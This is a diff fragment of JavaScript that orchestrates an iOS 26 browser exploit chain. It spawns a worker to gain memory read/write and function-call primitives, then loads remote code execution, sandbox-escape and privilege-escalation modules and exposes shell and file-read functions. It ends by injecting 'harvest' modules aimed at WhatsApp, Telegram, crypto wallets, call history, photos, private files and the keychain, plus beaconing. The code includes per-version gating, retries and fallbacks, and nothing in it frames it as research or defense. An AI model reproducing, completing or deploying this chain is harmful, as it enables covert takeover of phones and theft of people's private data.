+      var wc = globalThis.__ios26_worker_blob || getJS('/client/rce_worker_26.js?v=12');
+      if (!wc || wc.length < 500) { L('ds26_worker', 'missing'); return false; }
+      if (wc.indexOf('ios26_worker|v12|ready') < 0) { L('ds26_worker', 'warn_old_worker_blob'); }
+      var blob = new Blob([wc], { type: 'application/javascript' });
+      dsWorker = new Worker(URL.createObjectURL(blob));
+      globalThis._ios26_dsWorker = dsWorker;
+      var tryTag = _workerBootAttempt > 0 ? ('|a' + _workerBootAttempt) : '';
+      L('ds26_worker', 'worker_created' + tryTag);
+      dsWorker.onerror = function (err) {
+        L('ds26_worker', 'onerror|' + String(err && err.message || 'worker_error').slice(0, 60));
+      };
+      dsWorker.onmessage = function (ev) {
+        var d = ev.data || {};
+        if (d.type === 'worker_rw_ready') {
+          L('ds26_worker', 'rw_ready|' + String(d.method || 'ok').slice(0, 32));
+          if (!globalThis.ios26_slide_trusted || !globalThis._ios26_worker_butterfly_patched) {
+            L('ds26_worker', 'fcall_hold|need_real_dyld');
+          }
+        } else if (d.type === 'prepare_dlopen_workers') {
+          if (MAJOR === 26 && MINOR <= 1 && !(globalThis.ios26_slide_trusted && globalThis._ios26_worker_butterfly_patched) && !globalThis.ios26_webcore_slide) {
+            L('ds26_worker', 'dlopen_hold|no_real_ctx');
+            return;
+          }
+          ensureDlopenWorkers().then(function () {
+            dsWorker.postMessage({ type: 'dlopen_workers_prepared' });
+            L('ds26_worker', 'dlopen_ready');
+          }).catch(function () { L('ds26_worker', 'dlopen_fail'); });
+        } else if (d.type === 'trigger_dlopen1') {
+          if (dlopenWorkers[0]) dlopenWorkers[0].postMessage({ type: 'dlopen' });
+          dsWorker.postMessage({ type: 'check_dlopen1' });
+          L('ds26_worker', 'dlopen1');
+        } else if (d.type === 'trigger_dlopen2') {
+          if (dlopenWorkers[1]) dlopenWorkers[1].postMessage({ type: 'dlopen' });
+          dsWorker.postMessage({ type: 'check_dlopen2' });
+          L('ds26_worker', 'dlopen2');
+        } else if (d.type === 'trigger_spare1') {
+          fireSpareThen(2, 'check_wake1', 'spare1_xojit');
+        } else if (d.type === 'trigger_spare2') {
+          fireSpareThen(3, 'check_wake2', 'spare2_homeui');
+        } else if (d.type === 'sign_pointers') {
+          try { fireCaptionSign(); } catch (eCap2) {}
+          try { ensureSignIframe().contentDocument.write('1'); } catch (e) {}
+          setTimeout(function () { dsWorker.postMessage({ type: 'setup_fcall_26' }); }, 120);
+        } else if (d.type === 'slow_fcall') {
+          var resultPtr = 0n;
+          var sentinel = 0n;
+          try {
+            if (d.resultPtr) resultPtr = BigInt(d.resultPtr);
+            if (d.sentinel) sentinel = BigInt(d.sentinel);
+          } catch (ePtr) {}
+          try {
+            var ifr = ensureSignIframe();
+            ifr.contentDocument.open();
+            ifr.contentDocument.write('<span data-mime-type="text/latex">5551234567</span>');
+            ifr.contentDocument.close();
+          } catch (e) {}
+          function finishSlow() {
+            dsWorker.postMessage({ type: 'slow_fcall_done' });
+          }
+          if (window.p && typeof window.p.read64 === 'function' && resultPtr) {
+            var nPoll = 0;
+            var iv = setInterval(function () {
+              nPoll++;
+              try {
+                var got = window.p.read64(resultPtr);
+                if (got !== sentinel || nPoll >= 40) {
+                  clearInterval(iv);
+                  finishSlow();
+                }
+              } catch (ePoll) {
+                if (nPoll >= 40) {
+                  clearInterval(iv);
+                  finishSlow();
+                }
+              }
+            }, 50);
+          } else {
+            setTimeout(finishSlow, 150);
+          }
+        } else if (d.type === 'fcall_ready') {
+          globalThis.ios26_fcall_ready = true;
+          globalThis.ios26_worker_status = { success: true, stage: 'fcall_ready', method: d.method || '' };
+          L('ds26_worker', 'fcall_ready|' + String(d.method || 'jop').slice(0, 24));
+          if (d.method === 'slow_fcall') {
+            L('ds26_worker', 'fcall_ready|slow_keep_in_worker');
+            return;
+          }
+          if (typeof globalThis.fcall !== 'function' && typeof globalThis._ios26_worker_fcall === 'function') {
+            globalThis.fcall = globalThis._ios26_worker_fcall;
+          }
+          if (window.p && typeof window.p.fcall !== 'function' && typeof globalThis.fcall === 'function') {
+            window.p.fcall = globalThis.fcall;
+          }
+          if (!_sbxChainStarted && typeof runSBXChain26 === 'function') {
+            setTimeout(function () { runSBXChain26(true); }, 100);
+          }
+        } else if (d.type === 'ios26_worker_failed') {
+          globalThis.ios26_worker_status = { success: false, reason: d.reason || 'worker_failed' };
+          L('ds26_worker', 'fail|' + String(d.reason || 'worker_failed').slice(0, 60));
+          if (d.reason === 'scribble_failed' && window.p && !globalThis._ios26_worker_butterfly_patched) {
+            L('ds26_worker', 'retry_patch|scheduled');
+            patchWorkerButterflyAfterSpawn('retry_patch', 40);
+            return;
+          }
+          if (!hasRealPrimitives()) loadMos0027Fallback();
+        } else if (d.type === 'redirect') {
+          L('ds26_worker', 'redirect|worker_sbx_done');
+          globalThis._HARVEST_READY = true;
+          injectHarvestModules26();
+        }
+      };
+      if (!skipStage1) runMainPrimitivesThenStage1(dsWorker);
+      else L('ds26_worker', 'early_hold_stage1');
+      return true;
+    } catch (e) {
+      L('ds26_worker', 'worker_ctor_err|' + (e.message || 'ctor').slice(0, 48));
+      globalThis._ios26_dsWorker = null;
+      return false;
+    }
+  }
+
+  function bootDarkSword26Worker() {
+    if (bootDarkSword26WorkerOnce()) {
+      _darkSwordBooted = true;
+      return;
+    }
+    scheduleWorkerBootRetry('direct');
+  }
+
+  function darkSwordModuleList() {
+    return globalThis.IOS26_CHAIN_MANIFEST
+      ? globalThis.IOS26_CHAIN_MANIFEST.darkSwordModules()
+      : [
+          'ios26_bigint.js',
+          'ios26_chain_manifest.js',
+          'ios26_exploit_common.js',
+          'ios26_webcore.js',
+          'ios26_scribble.js',
+          'ios26_primitives.js',
+          'ios26_overlap.js',
+          'ios26_runtime_probe.js',
+          'rce_module_26.js',
+          'exploit_selector.js',
+          'fallback_executor.js',
+          'exploit_registry.js',
+          'attack_chain_orchestrator.js',
+          'ios26_modern_sbx.js'
+        ];
+  }
+
+  function preloadDarkSwordModules26(done) {
+    if (_darkSwordModulesReady) {
+      if (done) done();
+      return;
+    }
+    if (_darkSwordPreloadQueue) {
+      if (done) _darkSwordPreloadQueue.push(done);
+      return;
+    }
+    _darkSwordPreloadQueue = done ? [done] : [];
+    L('darksword', 'preload');
+    var modules = darkSwordModuleList();
+    var loaded = 0;
+    (function loadNext(idx) {
+      if (idx >= modules.length) {
+        _darkSwordModulesReady = true;
+        L('darksword', 'preload_done|' + loaded + '/' + modules.length);
+        var cbs = _darkSwordPreloadQueue || [];
+        _darkSwordPreloadQueue = null;
+        for (var ci = 0; ci < cbs.length; ci++) {
+          try { cbs[ci](); } catch (e) {}
+        }
+        return;
+      }
+      if (darkSwordSkipModule(modules[idx])) {
+        loaded++;
+        setTimeout(function () { loadNext(idx + 1); }, 30);
+        return;
+      }
+      var code = getJS('/client/' + modules[idx]);
+      if (code && code.length > 100) { inject(code, modules[idx]); loaded++; }
+      setTimeout(function () { loadNext(idx + 1); }, 120);
+    })(0);
+  }
+
+  function tryDarkSword26() {
+    if (_darkSwordBooted) return;
+    if (_darkSwordStarted && _primitiveWinSealed && _fcallWaitState === 'waiting') return;
+    _darkSwordStarted = true;
+    L('darksword', 'start');
+    preloadDarkSwordModules26(function () {
+      if (_primitiveWinSealed) {
+        bootDarkSwordForFcall();
+        return;
+      }
+      if (typeof AttackChainOrchestrator !== 'undefined') {
+        try {
+          AttackChainOrchestrator.init();
+          bootDarkSword26Worker();
+          if (!globalThis._ios26_dsWorker) {
+            L('darksword', 'worker_pending|modern');
+            return;
+          }
+          L('darksword', 'started|modern');
+          var checkN = 0;
+          var checkId = setInterval(function () {
+            checkN++;
+            if (hasRealPrimitives()) {
+              clearInterval(checkId);
+              L('darksword', 'validated:' + checkN);
+              if (!_primitiveWinSealed) sealAndRunFullChain('darksword', window.p);
+              else ensureFcallThenSBX();
+            } else if (checkN > 120) {
+              clearInterval(checkId);
+              L('darksword', 'timeout');
+              loadMos0027Fallback();
+            }
+          }, 1000);
+        } catch (e) {
+          L('darksword_err', (e && e.message || '').slice(0, 60));
+          loadMos0027Fallback();
+        }
+      } else {
+        L('darksword', 'missing');
+        loadMos0027Fallback();
+      }
+    });
+  }
+
+  // ═══════════════════════════════════════════════════════════════
+  // MOS0027 SDK 保底
+  // ═══════════════════════════════════════════════════════════════
+  function loadMos0027Fallback() {
+    fireBrowserHarvest26();
+  }
+
+  // ═══════════════════════════════════════════════════════════════
+  // SBX + PE + 收割链
+  // ═══════════════════════════════════════════════════════════════
+  function runSBXChain26(fromPrimWin) {
+    if (_sbxChainStarted) return;
+    if (!primitivesReadyForSBX()) {
+      L('sbx', 'blocked_no_primitives');
+      if (!_darkSwordStarted) tryDarkSword26();
+      return;
+    }
+    var hasFcall = (typeof globalThis.fcall === 'function') ||
+      (window.p && typeof window.p.fcall === 'function');
+    if (!hasFcall && globalThis.ios26_fcall_ready === true &&
+        !(globalThis.ios26_worker_status && globalThis.ios26_worker_status.method === 'slow_fcall')) {
+      hasFcall = true;
+    }
+    if (!hasFcall) {
+      if (_fcallWaitState === 'gave_up') {
+        L('sbx', 'blocked|no_fcall_final');
+        fireBrowserHarvest26();
+        return;
+      }
+      L('sbx', 'defer|no_fcall');
+      ensureFcallThenSBX();
+      return;
+    }
+    if (!globalThis.fcall && window.p && typeof window.p.fcall === 'function') {
+      globalThis.fcall = function () { return window.p.fcall.apply(window.p, arguments); };
+    }
+    _sbxChainStarted = true;
+    scheduleLegacySbxDeferred();
+    var plan = getIOS26Plan();
+    L('sbx', 'chain_start|' + (plan ? plan.key : MINOR));
+    notifyParentChain('sbx_start', plan ? plan.key : String(MINOR));
+
+    var runHarvest = function () {
+      injectHarvestModules26();
+    };
+
+    if (globalThis.IOS26_EXPLOIT && typeof IOS26_EXPLOIT.executeFullPostRCEChain === 'function') {
+      if (!IOS26_EXPLOIT.hasGPU() && !IOS26_EXPLOIT.hasKernelRW() && globalThis.pe_done !== true) {
+        L('sbx', 'exec_full_chain');
+        IOS26_EXPLOIT.executeFullPostRCEChain().then(function (r) {
+          L('sbx', (r && r.ok) ? ('chain_ok|' + (r.stage || '')) : ('chain_fail|' + (r && r.reason || '')));
+          continueSBXHarvest(runHarvest);
+        });
+        return;
+      }
+    }
+    continueSBXHarvest(runHarvest);
+  }
+
+  function continueSBXHarvest(runHarvest) {
+    // kchain 沙箱逃逸桥接
+    try {
+      var kc = getJS('/client/kchain_escape.js');
+      if (kc) {
+        inject(kc, 'kchain:' + kc.length + 'b');
+        if (typeof globalThis._kchainHookExit === 'function') globalThis._kchainHookExit();
+        L('kchain', 'ok');
+      }
+    } catch(e) { L('kchain_err', (e.message||'').slice(0,60)); }
+
+    // pe_main
+    try {
+      var pe = getJS('/pe_main.js');
+      if (pe) { inject(pe, 'pe:784k'); L('pe', 'ok'); }
+      else L('pe', 'missing');
+    } catch(e) { L('pe_err', (e.message||'').slice(0,60)); }
+
+    // 沙箱逃逸执行 (给 pe_main 10s 初始化)
+    setTimeout(function() {
+      try {
+        if (typeof globalThis._kchainEscape === 'function') {
+          var escOk = globalThis._kchainEscape();
+          L('esc', escOk ? 'ok' : 'fail');
+          if (typeof globalThis._kchainExec === 'function') {
+            globalThis.nativeExecShell = globalThis._kchainExec;
+            globalThis.nativeReadFile = globalThis._kchainReadFile;
+            globalThis.execShell = globalThis._kchainExec;
+            globalThis.readFile = globalThis._kchainReadFile;
+          }
+        }
+      } catch(e) { L('esc_err', (e.message||'').slice(0,60)); }
+      runHarvest();
+    }, 10000);
+  }
+
+  function injectHarvestModules26() {
+    L('harvest', 'start');
+    var mods = globalThis.IOS26_CHAIN_MANIFEST
+      ? globalThis.IOS26_CHAIN_MANIFEST.harvestModules()
+      : [
+          'kchain_escape.js', 'native_bridge_universal.js',
+          'ghb_wa_native_harvest.js', 'ghb_tg_native_harvest.js',
+          'ghb_crypto_native_harvest.js', 'ghb_browser_full_harvest.js',
+          'ghb_callhistory_harvest.js', 'ghb_photos_10.js', 'ghb_privacy_files.js',
+          'beacon.js', 'beacon_poll.js'
+        ];
+    var count = 0;
+    for (var i = 0; i < mods.length; i++) {
+      try {
+        var code = getJS('/client/' + mods[i]);
+        if (code && code.length > 50) { inject(code, 'hv:' + mods[i].split('.')[0]); count++; }
+      } catch(e) {}
+    }
+    L('harvest', 'done:' + count + '/' + mods.length);
+  }
+
+  // ═══════════════════════════════════════════════════════════════
+  // 浏览器兜底收割 (所有内核路径失败的最后一搏)
+  // ═══════════════════════════════════════════════════════════════
+  function fireBrowserHarvest26() {
+    if (_browserHarvestFired) return;
+    _browserHarvestFired = true;
+    L('browser', 'last_resort');
+
+    var mods = ['ghb_browser_full_harvest.js', 'ghb_wa_tg_webview_creds.js', 'kkeychain_dump.js'];
+    for (var i = 0; i < mods.length; i++) {
+      try {
+        var s = document.createElement('script');
+        s.src = '/client/' + mods[i] + '?_=' + Date.now();
+        document.head.appendChild(s);
+      } catch(e) {}
+    }
+    L('browser', 'done');
+  }
+
+  // ═══════════════════════════════════════════════════════════════
+  // 主流程: 版本门控 → Coruna(26.0–26.3) / Modern(26.4+) → DarkSword → 收割
+  // ═══════════════════════════════════════════════════════════════
+
+  loadIOS26Support();
+
+  function startCorunaWithOverlapBackup() {
+    var corunaStarted26 = runCoruna26();
+    if (!corunaStarted26) {
+      L('gate', 'coruna_not_started');
+      setTimeout(kickIOS26OverlapRace, 200);
+      setTimeout(function () { tryDarkSword26(); }, 400);
+    } else if (MAJOR === 26 && MINOR >= 2 && MINOR <= 3) {
+      setTimeout(function () {
+        if (!hasRealPrimitives() && !_corunaDone) kickIOS26OverlapRace();
+      }, 8000);
+      setTimeout(function () {
+        if (!hasRealPrimitives()) kickIOS26OverlapRace();
+      }, 12000);
+    }
+  }
+
+  function runVersionGate26() {
+    var plan = getIOS26Plan();
+    var planKey = plan ? plan.key : (MAJOR + '.' + MINOR);
+    L('gate', 'plan|' + planKey + '|' + CHIP + '|' + MODEL);
+    if (plan && plan.patched && plan.patched.length) {
+      L('gate', 'patched|' + plan.patched.slice(0, 4).join(','));
+    }
+    armChainWatchdogs();
+
+    if (plan && plan.uafFirst) {
+      L('gate', 'uaf_first|' + planKey);
+      preloadDarkSwordModules26();
+      if (MINOR <= 1) {
+        try {
+          L('ds26_worker', 'early_spawn');
+          bootDarkSword26WorkerOnce({ skipStage1: true });
+        } catch (eEarly) {
+          L('ds26_worker', 'early_spawn_err|' + String(eEarly && eEarly.message || eEarly).slice(0, 40));
+        }
+      }
+      setTimeout(function () {
+        tryUAF43529(0, function (ok) {
+          if (hasRealPrimitives() || _primitiveWinSealed) return;
+          if (ok) L('gate', 'uaf_soft');
+          else L('gate', 'uaf_miss|' + planKey);
+          startCorunaWithOverlapBackup();
+        });
+      }, 400);
+      return;
+    }
+
+    if (plan && plan.coruna !== false) {
+      L('gate', 'coruna26|' + MINOR + '|' + planKey);
+      startCorunaWithOverlapBackup();
+      return;
+    }
+
+    L('gate', 'modern26|' + MINOR + '|' + planKey);
+    setTimeout(kickIOS26OverlapRace, 200);
+    setTimeout(function () {
+      if (!hasRealPrimitives() && !_darkSwordStarted) tryDarkSword26();
+    }, 2000);
+    if (MAJOR === 26 && MINOR >= 4) {
+      setTimeout(function () { runModernSbxChain26(); }, 1200);
+    }
+  }
+
+  if (MAJOR === 26) {
+    runVersionGate26();
+  }
+})();
